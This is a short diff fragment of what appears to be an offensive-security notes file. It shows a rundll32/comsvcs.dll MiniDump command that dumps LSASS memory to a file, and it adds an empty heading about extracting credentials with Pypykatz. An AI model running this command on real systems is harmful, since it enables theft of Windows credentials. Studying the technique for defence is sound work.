@@ -42,3 +42,8 @@ tasklist /svc
 rundll32 C:\windows\system32\comsvcs.dll, MiniDump <PID OF LSASS> C:\lsass.dmp full
 ```
 
+---
+
+## Using Pypykatz to extract credentials
+
+
